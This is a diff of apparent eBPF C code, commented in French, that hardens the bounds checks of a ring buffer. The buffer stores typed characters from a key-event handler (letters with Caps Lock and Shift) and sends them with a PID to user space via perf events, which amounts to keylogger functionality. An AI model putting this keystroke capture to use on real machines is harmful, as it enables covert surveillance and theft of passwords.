@@ -121,21 +121,21 @@ static inline int remove_from_buffer(struct msg_buffer *msg_buf) {
     return 0;
 }
 // Fonction pour lire le caractère à l'index "tail"
-static inline char read_from_buffer(struct msg_buffer *msg_buf, int index) {
-    // si index non spécifié, on lit le caractère à l'index "tail"
+static inline unsigned char read_from_buffer(struct msg_buffer *msg_buf, int index) {
+    unsigned int idx;
+
+    if (msg_buf->head == msg_buf->tail) {
+        return 0;
+    }
     if (index == -1) {
-        index = msg_buf->tail;
-        if(index < 0 || index >= MAX_MSG_SIZE) {
-            return -1;
-        }
+        idx = msg_buf->tail;
+    } else {
+        idx = (unsigned int)index;
     }
-    if (index < 0 || index >= MAX_MSG_SIZE) {
-        return -1;  // Retourne -1 si l'index est invalide
+    if (idx >= MAX_MSG_SIZE) {
+        return 0;
     }
-    if (msg_buf->tail == msg_buf->head) {
-        return -1;  // Retourne -1 si le tampon est vide
-    }
-    return msg_buf->msg[index];  // Retourne le caractère à l'index spécifié
+    return (unsigned char)msg_buf->msg[idx];
 }
 
 static inline int clear_buffer(struct msg_buffer *msg_buf) {
@@ -151,21 +151,34 @@ static inline int clear_buffer(struct msg_buffer *msg_buf) {
 //}
 
  static inline int display_buffer(struct pt_regs *ctx, struct msg_buffer *msg_buf, u32 pid) {
-     struct log_event event = {};
-     event.pid = pid;
+      
+      struct log_event event = {};
+      event.pid = pid;
+      
+      unsigned int head = msg_buf->head;
+      unsigned int tail = msg_buf->tail;
 
-     unsigned int i = msg_buf->tail;
-     unsigned int j = 0;
+      if (head >= MAX_MSG_SIZE) head = 0;
+      if (tail >= MAX_MSG_SIZE) tail = 0;
+    
+      unsigned int i = tail;
+      unsigned int j = 0;
 
-     while (i != msg_buf->head && j < MAX_MSG_SIZE - 1) {
-         char c = read_from_buffer(msg_buf, i);
-         event.msg[j++] = c;
-         i = (i + 1) % MAX_MSG_SIZE;
-     }
-
-     event.msg[j] = '\0';  // Terminer la chaîne
-
-     bpf_perf_event_output(ctx, &events, BPF_F_CURRENT_CPU, &event, sizeof(event));
+      while (i != head && j < MAX_MSG_SIZE - 1) {
+          if (i < MAX_MSG_SIZE) {
+              unsigned char c = msg_buf->msg[i];
+              if (j < MAX_MSG_SIZE) {
+                  event.msg[j] = c;
+                  j++;
+              }
+          }
+          i++;
+          if (i >= MAX_MSG_SIZE) i = 0;
+      }
+      if (j < MAX_MSG_SIZE) {
+          event.msg[j] = '\0';
+      }
+      bpf_perf_event_output(ctx, &events, BPF_F_CURRENT_CPU, &event, sizeof(event));
      return 0;
  }
 
@@ -174,7 +187,10 @@ static inline int clear_buffer(struct msg_buffer *msg_buf) {
 static inline int handle_key_event(struct pt_regs *ctx, struct msg_buffer *msg_buf, int key, int *capslock, int *shift) {
     // Si Capslock ou Shift est activé, on convertit la lettre en majuscule
     int is_uppercase = (*capslock || *shift);
-
+    
+    if (msg_buf->head >= MAX_MSG_SIZE) msg_buf->head = 0;
+    if (msg_buf->tail >= MAX_MSG_SIZE) msg_buf->tail = 0;
+    
     switch (key) {
         // Gestion des caractères alphabétiques (majuscule ou minuscule)
         case KEY_A ... KEY_Z:
